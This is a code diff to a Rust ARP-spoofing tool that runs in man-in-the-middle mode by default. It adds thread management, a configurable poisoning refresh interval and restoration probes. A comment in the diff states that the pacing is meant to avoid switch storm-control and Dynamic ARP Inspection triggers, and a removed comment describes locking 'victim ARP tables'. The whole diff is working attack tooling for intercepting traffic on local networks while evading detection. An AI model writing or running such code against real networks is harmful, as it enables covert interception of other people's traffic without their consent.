@@ -41,6 +41,8 @@ pub struct ArpSpoofer {
     targets: Arc<RwLock<HashMap<Ipv4Addr, Host>>>,
     running: Arc<AtomicBool>,
     mode: Arc<RwLock<SpooferMode>>,
+    worker_handle: Arc<parking_lot::Mutex<Option<thread::JoinHandle<()>>>>,
+    refresh_interval_ms: Arc<AtomicU64>,
     owner_token: Arc<()>,
 }
 
@@ -58,6 +60,8 @@ impl ArpSpoofer {
             targets: Arc::new(RwLock::new(HashMap::new())),
             running: Arc::new(AtomicBool::new(false)),
             mode: Arc::new(RwLock::new(SpooferMode::Mitm)),
+            worker_handle: Arc::new(parking_lot::Mutex::new(None)),
+            refresh_interval_ms: Arc::new(AtomicU64::new(1200)),
             owner_token: Arc::new(()),
         }
     }
@@ -76,6 +80,8 @@ impl ArpSpoofer {
             targets: Arc::new(RwLock::new(HashMap::new())),
             running: Arc::new(AtomicBool::new(false)),
             mode: Arc::new(RwLock::new(SpooferMode::Mitm)),
+            worker_handle: Arc::new(parking_lot::Mutex::new(None)),
+            refresh_interval_ms: Arc::new(AtomicU64::new(1200)),
             owner_token: Arc::new(()),
         }
     }
@@ -102,8 +108,19 @@ impl ArpSpoofer {
             targets: Arc::new(RwLock::new(HashMap::new())),
             running: Arc::new(AtomicBool::new(false)),
             mode: Arc::new(RwLock::new(SpooferMode::Mitm)),
+            worker_handle: Arc::new(parking_lot::Mutex::new(None)),
+            refresh_interval_ms: Arc::new(AtomicU64::new(1200)),
             owner_token: Arc::new(()),
         }
+    }
+
+    pub fn set_refresh_interval_ms(&self, ms: u64) {
+        self.refresh_interval_ms
+            .store(ms.clamp(500, 5000), Ordering::Relaxed);
+    }
+
+    pub fn refresh_interval_ms(&self) -> u64 {
+        self.refresh_interval_ms.load(Ordering::Relaxed)
     }
 
     pub fn mode(&self) -> SpooferMode {
@@ -181,6 +198,9 @@ impl ArpSpoofer {
 
     pub fn stop(&self) {
         self.running.store(false, Ordering::SeqCst);
+        if let Some(handle) = self.worker_handle.lock().take() {
+            let _ = handle.join();
+        }
         let targets = self
             .targets
             .write()
@@ -240,6 +260,18 @@ impl ArpSpoofer {
                     thread::sleep(Duration::from_millis(40));
                 }
             }
+
+            // Probe target hosts to verify restoration
+            for host in targets {
+                let probe = craft_directed_arp_request(
+                    host.mac,
+                    self.local_mac,
+                    self.gateway_ip,
+                    self.local_mac,
+                    host.ip,
+                );
+                let _ = sender.send_frame(&probe);
+            }
         }
     }
 
@@ -252,11 +284,12 @@ impl ArpSpoofer {
         let sender = Arc::clone(&self.sender);
         let running = Arc::clone(&self.running);
         let mode = Arc::clone(&self.mode);
+        let refresh_interval_ms = Arc::clone(&self.refresh_interval_ms);
         let local_mac = self.local_mac;
         let gateway_ip = self.gateway_ip;
         let gateway_mac = self.gateway_mac;
 
-        thread::spawn(move || {
+        let handle = thread::spawn(move || {
             while running.load(Ordering::Relaxed) {
                 let hosts: Vec<Host> = targets.read().values().cloned().collect();
                 if hosts.is_empty() {
@@ -272,33 +305,16 @@ impl ArpSpoofer {
                 let current_mode = *mode.read();
                 let num_hosts = hosts.len();
 
-                // High-efficiency adaptive pacing and frequency:
-                // - For small to medium networks (<= 10 targets), cycle at 5.5 Hz (180ms) with immediate dual-burst
-                //   and directed ARP requests to guarantee an unbreakable, instantaneous lock on victim ARP tables.
-                // - For large-scale networks (up to 500 hosts), pace transmissions smoothly across 400-500ms
-                //   so router ARP storm filters and NIC TX buffers are never overwhelmed.
-                let (target_cycle, per_host_delay, is_small_network) = if num_hosts <= 10 {
-                    (Duration::from_millis(180), Duration::ZERO, true)
-                } else if num_hosts <= 50 {
-                    (
-                        Duration::from_millis(250),
-                        Duration::from_micros(1000),
-                        false,
-                    )
-                } else if num_hosts <= 100 {
-                    (
-                        Duration::from_millis(350),
-                        Duration::from_micros(1000),
-                        false,
-                    )
+                // Paced ARP refresh (defaulting to 1.0 - 1.5s) to avoid switch storm-control and DAI triggers
+                let interval_ms = refresh_interval_ms.load(Ordering::Relaxed).clamp(500, 5000);
+                let target_cycle = Duration::from_millis(interval_ms);
+                let per_host_delay = if num_hosts <= 10 {
+                    Duration::ZERO
                 } else {
-                    let micros = (400_000 / num_hosts).clamp(400, 2000) as u64;
-                    (
-                        Duration::from_millis(500),
-                        Duration::from_micros(micros),
-                        false,
-                    )
+                    let micros = ((interval_ms * 400) / num_hosts as u64).clamp(400, 2500);
+                    Duration::from_micros(micros)
                 };
+                let is_small_network = num_hosts <= 5;
 
                 let sweep_start = std::time::Instant::now();
 
@@ -403,6 +419,7 @@ impl ArpSpoofer {
                 }
             }
         });
+        *self.worker_handle.lock() = Some(handle);
     }
 }
 
